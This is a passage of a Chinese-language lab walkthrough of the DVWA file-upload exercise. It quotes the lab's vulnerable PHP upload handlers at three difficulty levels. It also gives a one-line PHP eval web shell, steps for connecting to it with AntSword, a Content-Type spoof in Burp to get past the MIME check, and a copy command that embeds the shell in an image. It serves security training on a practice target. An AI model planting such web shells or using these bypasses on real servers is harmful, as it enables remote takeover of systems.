+</span></span></span><span class=line><span class=cl><span class=err>    $target_path  = DVWA_WEB_PAGE_TO_ROOT . &#34;hackable/uploads/&#34;;
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>    // 获取上传文件的原始名称，并将其附加到目标路径上，以构建完整的文件存储路径
+</span></span></span><span class=line><span class=cl><span class=err>    $target_path .= basename( $_FILES[ &#39;uploaded&#39; ][ &#39;name&#39; ] );
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>    // 使用PHP内置函数move_uploaded_file尝试将临时文件移动到目标路径
+</span></span></span><span class=line><span class=cl><span class=err>    if( !move_uploaded_file( $_FILES[ &#39;uploaded&#39; ][ &#39;tmp_name&#39; ], $target_path ) ) {
+</span></span></span><span class=line><span class=cl><span class=err>        // 如果文件未成功移动（例如，由于权限问题或文件大小超出限制等），输出错误信息
+</span></span></span><span class=line><span class=cl><span class=err>        $html .= &#39;&lt;pre&gt;Your image was not uploaded.&lt;/pre&gt;&#39;;
+</span></span></span><span class=line><span class=cl><span class=err>    }
+</span></span></span><span class=line><span class=cl><span class=err>    else {
+</span></span></span><span class=line><span class=cl><span class=err>        // 文件成功上传至指定位置，输出成功信息
+</span></span></span><span class=line><span class=cl><span class=err>        $html .= &#34;&lt;pre&gt;{$target_path} successfully uploaded!&lt;/pre&gt;&#34;;
+</span></span></span><span class=line><span class=cl><span class=err>    }
+</span></span></span><span class=line><span class=cl><span class=err>}
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>// 注解：
+</span></span></span><span class=line><span class=cl><span class=err>// 上述代码实现了一个简单的文件上传功能，但缺少必要的安全验证，如文件类型检查、文件大小限制以及防止文件名注入攻击等。
+</span></span></span><span class=line><span class=cl><span class=err>// 在实际生产环境中，应在将文件移动到目标路径之前，添加详细的验证和清理步骤以确保上传行为的安全性。
+</span></span></span><span class=line><span class=cl><span class=err>?&gt;
+</span></span></span></code></pre></td></tr></table></div></div><p>2、Low级别没有对上传的文件进行任何限制，我们可以直接上传一句话木马，然后使用中国蚁剑连接。</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-php data-lang=php><span class=line><span class=cl><span class=o>&lt;?</span><span class=nx>php</span> <span class=o>@</span><span class=k>eval</span><span class=p>(</span><span class=nv>$_POST</span><span class=p>[</span><span class=s1>&#39;attack&#39;</span><span class=p>])</span> <span class=cp>?&gt;</span><span class=err>
+</span></span></span></code></pre></td></tr></table></div></div><p><a class=post-img-view data-fancybox=gallery href=/images/blog/blog-4444c900e7bb.webp><img src=/images/blog/blog-4444c900e7bb.webp alt="File Upload 页面选中 1.php 上传，提示 ../../hackable/uploads/1.php successfully uploaded!" loading=lazy decoding=async width=648 height=321></a></p><p>使用蚁剑连接一句话木马</p><ol><li><p>启动AntSword应用后，在界面的任意空白区域点击鼠标右键，这时会出现一个菜单。在弹出的菜单中，选择「添加数据」选项。 <a class=post-img-view data-fancybox=gallery href=/images/blog/blog-7ee783c95007.webp><img src=/images/blog/blog-7ee783c95007.webp alt="屏幕截图 2024-05-11 104500" loading=lazy decoding=async width=1188 height=747></a></p></li><li><p>进入到添加数据的页面，根据屏幕提示填写所需的信息。确保每一项必填内容都已正确无误地填写完毕，点击「测试连接」按钮，检查连接是否成功。 <a class=post-img-view data-fancybox=gallery href=/images/blog/blog-28a0a5c0f73b.webp><img src=/images/blog/blog-28a0a5c0f73b.webp alt="屏幕截图 2024-05-11 104740" loading=lazy decoding=async width=1169 height=792></a></p></li><li><p>填写完成后，点击页面中的「添加」按钮，这时候你刚刚输入的信息会被保存为一个新的Shell条目，并能在数据管理列表中看到它。 <a class=post-img-view data-fancybox=gallery href=/images/blog/blog-7374c95f368a.webp><img src=/images/blog/blog-7374c95f368a.webp alt="中国蚁剑的数据管理里新增一条 http://127.0.0.1/DVWA-master/&mldr; 的记录" loading=lazy decoding=async width=1194 height=382></a></p></li><li><p>接下来，双击这个新添加的Shell条目，系统将带你进入该Shell对应的文件管理界面，从而可以进一步操作和管理相关文件。 <a class=post-img-view data-fancybox=gallery href=/images/blog/blog-f3f42cc35185.webp><img src=/images/blog/blog-f3f42cc35185.webp alt="蚁剑文件列表打开 uploads 目录，1.php 大小 32 b（红框）" loading=lazy decoding=async width=1532 height=529></a></p></li></ol><p>连接木马成功后，直接获取Webshell，可以在服务器上进行任意操作。</p><h2 id=medium>Medium<a hidden class=anchor aria-hidden=true href=#medium>#</a></h2><p>1、分析网页源代码</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt> 1
+</span><span class=lnt> 2
+</span><span class=lnt> 3
+</span><span class=lnt> 4
+</span><span class=lnt> 5
+</span><span class=lnt> 6
+</span><span class=lnt> 7
+</span><span class=lnt> 8
+</span><span class=lnt> 9
+</span><span class=lnt>10
+</span><span class=lnt>11
+</span><span class=lnt>12
+</span><span class=lnt>13
+</span><span class=lnt>14
+</span><span class=lnt>15
+</span><span class=lnt>16
+</span><span class=lnt>17
+</span><span class=lnt>18
+</span><span class=lnt>19
+</span><span class=lnt>20
+</span><span class=lnt>21
+</span><span class=lnt>22
+</span><span class=lnt>23
+</span><span class=lnt>24
+</span><span class=lnt>25
+</span><span class=lnt>26
+</span><span class=lnt>27
+</span><span class=lnt>28
+</span><span class=lnt>29
+</span><span class=lnt>30
+</span><span class=lnt>31
+</span><span class=lnt>32
+</span><span class=lnt>33
+</span><span class=lnt>34
+</span><span class=lnt>35
+</span><span class=lnt>36
+</span><span class=lnt>37
+</span><span class=lnt>38
+</span><span class=lnt>39
+</span><span class=lnt>40
+</span><span class=lnt>41
+</span><span class=lnt>42
+</span><span class=lnt>43
+</span><span class=lnt>44
+</span><span class=lnt>45
+</span><span class=lnt>46
+</span><span class=lnt>47
+</span><span class=lnt>48
+</span><span class=lnt>49
+</span><span class=lnt>50
+</span><span class=lnt>51
+</span><span class=lnt>52
+</span><span class=lnt>53
+</span><span class=lnt>54
+</span><span class=lnt>55
+</span><span class=lnt>56
+</span><span class=lnt>57
+</span><span class=lnt>58
+</span><span class=lnt>59
+</span><span class=lnt>60
+</span><span class=lnt>61
+</span><span class=lnt>62
+</span><span class=lnt>63
+</span><span class=lnt>64
+</span><span class=lnt>65
+</span><span class=lnt>66
+</span><span class=lnt>67
+</span><span class=lnt>68
+</span><span class=lnt>69
+</span><span class=lnt>70
+</span><span class=lnt>71
+</span><span class=lnt>72
+</span><span class=lnt>73
+</span><span class=lnt>74
+</span><span class=lnt>75
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-php data-lang=php><span class=line><span class=cl><span class=o>&lt;?</span><span class=nx>php</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl><span class=k>if</span><span class=p>(</span> <span class=nx>isset</span><span class=p>(</span> <span class=nv>$_POST</span><span class=p>[</span> <span class=s1>&#39;Upload&#39;</span> <span class=p>]</span> <span class=p>)</span> <span class=p>)</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>	<span class=c1>// Where are we going to be writing to?
+</span></span></span><span class=line><span class=cl>	<span class=nv>$target_path</span>  <span class=o>=</span> <span class=nx>DVWA_WEB_PAGE_TO_ROOT</span> <span class=o>.</span> <span class=s2>&#34;hackable/uploads/&#34;</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>	<span class=nv>$target_path</span> <span class=o>.=</span> <span class=nx>basename</span><span class=p>(</span> <span class=nv>$_FILES</span><span class=p>[</span> <span class=s1>&#39;uploaded&#39;</span> <span class=p>][</span> <span class=s1>&#39;name&#39;</span> <span class=p>]</span> <span class=p>);</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>	<span class=c1>// File information
+</span></span></span><span class=line><span class=cl>	<span class=nv>$uploaded_name</span> <span class=o>=</span> <span class=nv>$_FILES</span><span class=p>[</span> <span class=s1>&#39;uploaded&#39;</span> <span class=p>][</span> <span class=s1>&#39;name&#39;</span> <span class=p>];</span>
+</span></span><span class=line><span class=cl>	<span class=nv>$uploaded_type</span> <span class=o>=</span> <span class=nv>$_FILES</span><span class=p>[</span> <span class=s1>&#39;uploaded&#39;</span> <span class=p>][</span> <span class=s1>&#39;type&#39;</span> <span class=p>];</span>
+</span></span><span class=line><span class=cl>	<span class=nv>$uploaded_size</span> <span class=o>=</span> <span class=nv>$_FILES</span><span class=p>[</span> <span class=s1>&#39;uploaded&#39;</span> <span class=p>][</span> <span class=s1>&#39;size&#39;</span> <span class=p>];</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>	<span class=c1>// Is it an image?
+</span></span></span><span class=line><span class=cl>	<span class=k>if</span><span class=p>(</span> <span class=p>(</span> <span class=nv>$uploaded_type</span> <span class=o>==</span> <span class=s2>&#34;image/jpeg&#34;</span> <span class=o>||</span> <span class=nv>$uploaded_type</span> <span class=o>==</span> <span class=s2>&#34;image/png&#34;</span> <span class=p>)</span> <span class=o>&amp;&amp;</span>
+</span></span><span class=line><span class=cl>		<span class=p>(</span> <span class=nv>$uploaded_size</span> <span class=o>&lt;</span> <span class=mi>100000</span> <span class=p>)</span> <span class=p>)</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>		<span class=c1>// Can we move the file to the upload folder?
+</span></span></span><span class=line><span class=cl>		<span class=k>if</span><span class=p>(</span> <span class=o>!</span><span class=nx>move_uploaded_file</span><span class=p>(</span> <span class=nv>$_FILES</span><span class=p>[</span> <span class=s1>&#39;uploaded&#39;</span> <span class=p>][</span> <span class=s1>&#39;tmp_name&#39;</span> <span class=p>],</span> <span class=nv>$target_path</span> <span class=p>)</span> <span class=p>)</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>			<span class=c1>// No
+</span></span></span><span class=line><span class=cl>			<span class=nv>$html</span> <span class=o>.=</span> <span class=s1>&#39;&lt;pre&gt;Your image was not uploaded.&lt;/pre&gt;&#39;</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>		<span class=p>}</span>
+</span></span><span class=line><span class=cl>		<span class=k>else</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>			<span class=c1>// Yes!
+</span></span></span><span class=line><span class=cl>			<span class=nv>$html</span> <span class=o>.=</span> <span class=s2>&#34;&lt;pre&gt;</span><span class=si>{</span><span class=nv>$target_path</span><span class=si>}</span><span class=s2> succesfully uploaded!&lt;/pre&gt;&#34;</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>		<span class=p>}</span>
+</span></span><span class=line><span class=cl>	<span class=p>}</span>
+</span></span><span class=line><span class=cl>	<span class=k>else</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>		<span class=c1>// Invalid file
+</span></span></span><span class=line><span class=cl>		<span class=nv>$html</span> <span class=o>.=</span> <span class=s1>&#39;&lt;pre&gt;Your image was not uploaded. We can only accept JPEG or PNG images.&lt;/pre&gt;&#39;</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>	<span class=p>}</span>
+</span></span><span class=line><span class=cl><span class=p>}</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl><span class=cp>?&gt;</span><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>    
+</span></span></span><span class=line><span class=cl><span class=err>    
+</span></span></span><span class=line><span class=cl><span class=err>    
+</span></span></span><span class=line><span class=cl><span class=err>    
+</span></span></span><span class=line><span class=cl><span class=err>    
+</span></span></span><span class=line><span class=cl><span class=err>&lt;?php
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>// 检查是否设置了 &#39;Upload&#39; POST 参数，这通常意味着文件上传表单已被提交
+</span></span></span><span class=line><span class=cl><span class=err>if( isset( $_POST[ &#39;Upload&#39; ] ) ) {
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>    // 设置目标上传路径，结合DVWA_WEB_PAGE_TO_ROOT常量定位到uploads目录下
+</span></span></span><span class=line><span class=cl><span class=err>    $target_path  = DVWA_WEB_PAGE_TO_ROOT . &#34;hackable/uploads/&#34;;
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>    // 使用原始文件名构建完整的文件保存路径
+</span></span></span><span class=line><span class=cl><span class=err>    $target_path .= basename( $_FILES[ &#39;uploaded&#39; ][ &#39;name&#39; ] );
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>    // 获取上传文件的信息
+</span></span></span><span class=line><span class=cl><span class=err>    $uploaded_name = $_FILES[ &#39;uploaded&#39; ][ &#39;name&#39; ];      // 文件名
+</span></span></span><span class=line><span class=cl><span class=err>    $uploaded_type = $_FILES[ &#39;uploaded&#39; ][ &#39;type&#39; ];      // 文件类型（MIME类型）
+</span></span></span><span class=line><span class=cl><span class=err>    $uploaded_size = $_FILES[ &#39;uploaded&#39; ][ &#39;size&#39; ];      // 文件大小
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>    // 检查文件是否为允许的图像格式（JPEG或PNG）且文件大小小于100KB
+</span></span></span><span class=line><span class=cl><span class=err>    if( ( $uploaded_type == &#34;image/jpeg&#34; || $uploaded_type == &#34;image/png&#34; ) &amp;&amp; 
+</span></span></span><span class=line><span class=cl><span class=err>        ( $uploaded_size &lt; 100000 ) ) {
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>        // 尝试将上传的临时文件移动到指定的目标路径
+</span></span></span><span class=line><span class=cl><span class=err>        if( !move_uploaded_file( $_FILES[ &#39;uploaded&#39; ][ &#39;tmp_name&#39; ], $target_path ) ) {
+</span></span></span><span class=line><span class=cl><span class=err>            // 如果文件无法移动（可能是权限问题或路径错误），输出错误信息
+</span></span></span><span class=line><span class=cl><span class=err>            $html .= &#39;&lt;pre&gt;Your image was not uploaded.&lt;/pre&gt;&#39;;
+</span></span></span><span class=line><span class=cl><span class=err>        }
+</span></span></span><span class=line><span class=cl><span class=err>        else {
+</span></span></span><span class=line><span class=cl><span class=err>            // 文件成功上传，输出成功信息及上传后的文件路径
+</span></span></span><span class=line><span class=cl><span class=err>            $html .= &#34;&lt;pre&gt;{$target_path} successfully uploaded!&lt;/pre&gt;&#34;;
+</span></span></span><span class=line><span class=cl><span class=err>        }
+</span></span></span><span class=line><span class=cl><span class=err>    }
+</span></span></span><span class=line><span class=cl><span class=err>    else {
+</span></span></span><span class=line><span class=cl><span class=err>        // 如果文件不是允许的类型或超过大小限制，输出错误信息
+</span></span></span><span class=line><span class=cl><span class=err>        $html .= &#39;&lt;pre&gt;Your image was not uploaded. We can only accept JPEG or PNG images.&lt;/pre&gt;&#39;;
+</span></span></span><span class=line><span class=cl><span class=err>    }
+</span></span></span><span class=line><span class=cl><span class=err>}
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>?&gt;
+</span></span></span></code></pre></td></tr></table></div></div><p>Medium级别限制上传文件类型只能为JPEG或PNG，同时限制文件大小不能超过100KB。这个时候再上传一句话木马，会提示上传失败。</p><p><a class=post-img-view data-fancybox=gallery href=/images/blog/blog-d93371c2f6db.webp><img src=/images/blog/blog-d93371c2f6db.webp alt="上传被拒：We can only accept JPEG or PNG images." loading=lazy decoding=async width=748 height=460></a></p><p>2、使用Burp Suite抓取一句话木马文件上传的包，发现上传的PHP文件类型在包里。</p><p><a class=post-img-view data-fancybox=gallery href=/images/blog/blog-6d6a8460fa4e.webp><img src=/images/blog/blog-6d6a8460fa4e.webp alt="Burp 拦截 multipart 请求，红框 filename=&ldquo;1.php&rdquo;" loading=lazy decoding=async width=1500 height=1145></a></p><p>修改1.php文件的文件类型为“image/png”，然后Foward。</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-fallback data-lang=fallback><span class=line><span class=cl>Content-Type: image/png; 
+</span></span></code></pre></td></tr></table></div></div><p><a class=post-img-view data-fancybox=gallery href=/images/blog/blog-92e7dabda7df.webp><img src=/images/blog/blog-92e7dabda7df.webp alt="同一请求里红框标出 Content-Type 被改成 image/png" loading=lazy decoding=async width=1468 height=819></a></p><p>虽然我们上传的文件是PHP文件，但还是可以通过修改网页HTTP报文中文件类型，来绕过网页白名单检查。</p><p><a class=post-img-view data-fancybox=gallery href=/images/blog/blog-16fdbca67ea5.webp><img src=/images/blog/blog-16fdbca67ea5.webp alt="改包后上传成功，提示 ../../hackable/uploads/1.php successfully uploaded!" loading=lazy decoding=async width=757 height=463></a></p><h2 id=high>High<a hidden class=anchor aria-hidden=true href=#high>#</a></h2><p>1、分析网页源代码</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt> 1
+</span><span class=lnt> 2
+</span><span class=lnt> 3
+</span><span class=lnt> 4
+</span><span class=lnt> 5
+</span><span class=lnt> 6
+</span><span class=lnt> 7
+</span><span class=lnt> 8
+</span><span class=lnt> 9
+</span><span class=lnt>10
+</span><span class=lnt>11
+</span><span class=lnt>12
+</span><span class=lnt>13
+</span><span class=lnt>14
+</span><span class=lnt>15
+</span><span class=lnt>16
+</span><span class=lnt>17
+</span><span class=lnt>18
+</span><span class=lnt>19
+</span><span class=lnt>20
+</span><span class=lnt>21
+</span><span class=lnt>22
+</span><span class=lnt>23
+</span><span class=lnt>24
+</span><span class=lnt>25
+</span><span class=lnt>26
+</span><span class=lnt>27
+</span><span class=lnt>28
+</span><span class=lnt>29
+</span><span class=lnt>30
+</span><span class=lnt>31
+</span><span class=lnt>32
+</span><span class=lnt>33
+</span><span class=lnt>34
+</span><span class=lnt>35
+</span><span class=lnt>36
+</span><span class=lnt>37
+</span><span class=lnt>38
+</span><span class=lnt>39
+</span><span class=lnt>40
+</span><span class=lnt>41
+</span><span class=lnt>42
+</span><span class=lnt>43
+</span><span class=lnt>44
+</span><span class=lnt>45
+</span><span class=lnt>46
+</span><span class=lnt>47
+</span><span class=lnt>48
+</span><span class=lnt>49
+</span><span class=lnt>50
+</span><span class=lnt>51
+</span><span class=lnt>52
+</span><span class=lnt>53
+</span><span class=lnt>54
+</span><span class=lnt>55
+</span><span class=lnt>56
+</span><span class=lnt>57
+</span><span class=lnt>58
+</span><span class=lnt>59
+</span><span class=lnt>60
+</span><span class=lnt>61
+</span><span class=lnt>62
+</span><span class=lnt>63
+</span><span class=lnt>64
+</span><span class=lnt>65
+</span><span class=lnt>66
+</span><span class=lnt>67
+</span><span class=lnt>68
+</span><span class=lnt>69
+</span><span class=lnt>70
+</span><span class=lnt>71
+</span><span class=lnt>72
+</span><span class=lnt>73
+</span><span class=lnt>74
+</span><span class=lnt>75
+</span><span class=lnt>76
+</span><span class=lnt>77
+</span><span class=lnt>78
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-php data-lang=php><span class=line><span class=cl><span class=o>&lt;?</span><span class=nx>php</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl><span class=k>if</span><span class=p>(</span> <span class=nx>isset</span><span class=p>(</span> <span class=nv>$_POST</span><span class=p>[</span> <span class=s1>&#39;Upload&#39;</span> <span class=p>]</span> <span class=p>)</span> <span class=p>)</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>	<span class=c1>// Where are we going to be writing to?
+</span></span></span><span class=line><span class=cl>	<span class=nv>$target_path</span>  <span class=o>=</span> <span class=nx>DVWA_WEB_PAGE_TO_ROOT</span> <span class=o>.</span> <span class=s2>&#34;hackable/uploads/&#34;</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>	<span class=nv>$target_path</span> <span class=o>.=</span> <span class=nx>basename</span><span class=p>(</span> <span class=nv>$_FILES</span><span class=p>[</span> <span class=s1>&#39;uploaded&#39;</span> <span class=p>][</span> <span class=s1>&#39;name&#39;</span> <span class=p>]</span> <span class=p>);</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>	<span class=c1>// File information
+</span></span></span><span class=line><span class=cl>	<span class=nv>$uploaded_name</span> <span class=o>=</span> <span class=nv>$_FILES</span><span class=p>[</span> <span class=s1>&#39;uploaded&#39;</span> <span class=p>][</span> <span class=s1>&#39;name&#39;</span> <span class=p>];</span>
+</span></span><span class=line><span class=cl>	<span class=nv>$uploaded_ext</span>  <span class=o>=</span> <span class=nx>substr</span><span class=p>(</span> <span class=nv>$uploaded_name</span><span class=p>,</span> <span class=nx>strrpos</span><span class=p>(</span> <span class=nv>$uploaded_name</span><span class=p>,</span> <span class=s1>&#39;.&#39;</span> <span class=p>)</span> <span class=o>+</span> <span class=mi>1</span><span class=p>);</span>
+</span></span><span class=line><span class=cl>	<span class=nv>$uploaded_size</span> <span class=o>=</span> <span class=nv>$_FILES</span><span class=p>[</span> <span class=s1>&#39;uploaded&#39;</span> <span class=p>][</span> <span class=s1>&#39;size&#39;</span> <span class=p>];</span>
+</span></span><span class=line><span class=cl>	<span class=nv>$uploaded_tmp</span>  <span class=o>=</span> <span class=nv>$_FILES</span><span class=p>[</span> <span class=s1>&#39;uploaded&#39;</span> <span class=p>][</span> <span class=s1>&#39;tmp_name&#39;</span> <span class=p>];</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>	<span class=c1>// Is it an image?
+</span></span></span><span class=line><span class=cl>	<span class=k>if</span><span class=p>(</span> <span class=p>(</span> <span class=nx>strtolower</span><span class=p>(</span> <span class=nv>$uploaded_ext</span> <span class=p>)</span> <span class=o>==</span> <span class=s2>&#34;jpg&#34;</span> <span class=o>||</span> <span class=nx>strtolower</span><span class=p>(</span> <span class=nv>$uploaded_ext</span> <span class=p>)</span> <span class=o>==</span> <span class=s2>&#34;jpeg&#34;</span> <span class=o>||</span> <span class=nx>strtolower</span><span class=p>(</span> <span class=nv>$uploaded_ext</span> <span class=p>)</span> <span class=o>==</span> <span class=s2>&#34;png&#34;</span> <span class=p>)</span> <span class=o>&amp;&amp;</span>
+</span></span><span class=line><span class=cl>		<span class=p>(</span> <span class=nv>$uploaded_size</span> <span class=o>&lt;</span> <span class=mi>100000</span> <span class=p>)</span> <span class=o>&amp;&amp;</span>
+</span></span><span class=line><span class=cl>		<span class=nx>getimagesize</span><span class=p>(</span> <span class=nv>$uploaded_tmp</span> <span class=p>)</span> <span class=p>)</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl>		<span class=c1>// Can we move the file to the upload folder?
+</span></span></span><span class=line><span class=cl>		<span class=k>if</span><span class=p>(</span> <span class=o>!</span><span class=nx>move_uploaded_file</span><span class=p>(</span> <span class=nv>$uploaded_tmp</span><span class=p>,</span> <span class=nv>$target_path</span> <span class=p>)</span> <span class=p>)</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>			<span class=c1>// No
+</span></span></span><span class=line><span class=cl>			<span class=nv>$html</span> <span class=o>.=</span> <span class=s1>&#39;&lt;pre&gt;Your image was not uploaded.&lt;/pre&gt;&#39;</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>		<span class=p>}</span>
+</span></span><span class=line><span class=cl>		<span class=k>else</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>			<span class=c1>// Yes!
+</span></span></span><span class=line><span class=cl>			<span class=nv>$html</span> <span class=o>.=</span> <span class=s2>&#34;&lt;pre&gt;</span><span class=si>{</span><span class=nv>$target_path</span><span class=si>}</span><span class=s2> succesfully uploaded!&lt;/pre&gt;&#34;</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>		<span class=p>}</span>
+</span></span><span class=line><span class=cl>	<span class=p>}</span>
+</span></span><span class=line><span class=cl>	<span class=k>else</span> <span class=p>{</span>
+</span></span><span class=line><span class=cl>		<span class=c1>// Invalid file
+</span></span></span><span class=line><span class=cl>		<span class=nv>$html</span> <span class=o>.=</span> <span class=s1>&#39;&lt;pre&gt;Your image was not uploaded. We can only accept JPEG or PNG images.&lt;/pre&gt;&#39;</span><span class=p>;</span>
+</span></span><span class=line><span class=cl>	<span class=p>}</span>
+</span></span><span class=line><span class=cl><span class=p>}</span>
+</span></span><span class=line><span class=cl>
+</span></span><span class=line><span class=cl><span class=cp>?&gt;</span><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>    
+</span></span></span><span class=line><span class=cl><span class=err>    
+</span></span></span><span class=line><span class=cl><span class=err>    
+</span></span></span><span class=line><span class=cl><span class=err>    
+</span></span></span><span class=line><span class=cl><span class=err>&lt;?php
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>// 检查是否设置了 &#39;Upload&#39; POST 参数，表明文件上传表单已被提交
+</span></span></span><span class=line><span class=cl><span class=err>if( isset( $_POST[ &#39;Upload&#39; ] ) ) {
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>    // 设置文件上传的目标目录，结合DVWA_WEB_PAGE_TO_ROOT常量定位到uploads文件夹
+</span></span></span><span class=line><span class=cl><span class=err>    $target_path  = DVWA_WEB_PAGE_TO_ROOT . &#34;hackable/uploads/&#34;;
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>    // 从上传文件名中提取文件的基本名称，包括其扩展名，用于构建完整的目标文件路径
+</span></span></span><span class=line><span class=cl><span class=err>    $target_path .= basename( $_FILES[ &#39;uploaded&#39; ][ &#39;name&#39; ] );
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>    // 获取上传文件的详细信息
+</span></span></span><span class=line><span class=cl><span class=err>    $uploaded_name = $_FILES[ &#39;uploaded&#39; ][ &#39;name&#39; ];       // 原始文件名
+</span></span></span><span class=line><span class=cl><span class=err>    $uploaded_ext  = substr( $uploaded_name, strrpos( $uploaded_name, &#39;.&#39; ) + 1); // 文件扩展名，通过查找最后一个点的位置来提取
+</span></span></span><span class=line><span class=cl><span class=err>    $uploaded_size = $_FILES[ &#39;uploaded&#39; ][ &#39;size&#39; ];       // 文件大小（字节）
+</span></span></span><span class=line><span class=cl><span class=err>    $uploaded_tmp  = $_FILES[ &#39;uploaded&#39; ][ &#39;tmp_name&#39; ];    // 上传文件的临时存储路径
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>    // 检查文件扩展名是否为允许的图像格式（不区分大小写），文件大小是否小于100KB，并确认是有效的图像文件
+</span></span></span><span class=line><span class=cl><span class=err>    if( ( strtolower( $uploaded_ext ) == &#34;jpg&#34; || strtolower( $uploaded_ext ) == &#34;jpeg&#34; || strtolower( $uploaded_ext ) == &#34;png&#34; ) &amp;&amp;
+</span></span></span><span class=line><span class=cl><span class=err>        ( $uploaded_size &lt; 100000 ) &amp;&amp;
+</span></span></span><span class=line><span class=cl><span class=err>        getimagesize( $uploaded_tmp ) ) { // 使用getimagesize()确保文件是可识别的图像
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>        // 尝试将上传的临时文件移动到指定的目标路径
+</span></span></span><span class=line><span class=cl><span class=err>        if( !move_uploaded_file( $uploaded_tmp, $target_path ) ) {
+</span></span></span><span class=line><span class=cl><span class=err>            // 如果文件未能成功移动（可能因权限问题或路径错误），输出错误信息
+</span></span></span><span class=line><span class=cl><span class=err>            $html .= &#39;&lt;pre&gt;Your image was not uploaded.&lt;/pre&gt;&#39;;
+</span></span></span><span class=line><span class=cl><span class=err>        }
+</span></span></span><span class=line><span class=cl><span class=err>        else {
+</span></span></span><span class=line><span class=cl><span class=err>            // 文件成功上传，输出包含文件路径的成功信息
+</span></span></span><span class=line><span class=cl><span class=err>            $html .= &#34;&lt;pre&gt;{$target_path} successfully uploaded!&lt;/pre&gt;&#34;;
+</span></span></span><span class=line><span class=cl><span class=err>        }
+</span></span></span><span class=line><span class=cl><span class=err>    }
+</span></span></span><span class=line><span class=cl><span class=err>    else {
+</span></span></span><span class=line><span class=cl><span class=err>        // 如果文件扩展名不符、过大或不是有效的图像文件，输出错误信息
+</span></span></span><span class=line><span class=cl><span class=err>        $html .= &#39;&lt;pre&gt;Your image was not uploaded. We can only accept JPEG or PNG images.&lt;/pre&gt;&#39;;
+</span></span></span><span class=line><span class=cl><span class=err>    }
+</span></span></span><span class=line><span class=cl><span class=err>}
+</span></span></span><span class=line><span class=cl><span class=err>
+</span></span></span><span class=line><span class=cl><span class=err>?&gt;
+</span></span></span></code></pre></td></tr></table></div></div><p>getimagesize()函数，用于获取图像文件的大小以及相关信息。该函数会检查图片文件头，如果不存在或不是一个有效的图像文件则报错。</p><p>1、我们可以准备一张图片和一句话木马的文件，通过 <code>copy</code> 命令将两个文件合并成一个文件。</p><p><a class=post-img-view data-fancybox=gallery href=/images/blog/blog-411d92b2fb28.webp><img src=/images/blog/blog-411d92b2fb28.webp alt="目录里并排的 muma.php 与 muma.png（图片马）" loading=lazy decoding=async width=787 height=57></a></p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-fallback data-lang=fallback><span class=line><span class=cl>copy muma.png/b + muma.php/a 1.png
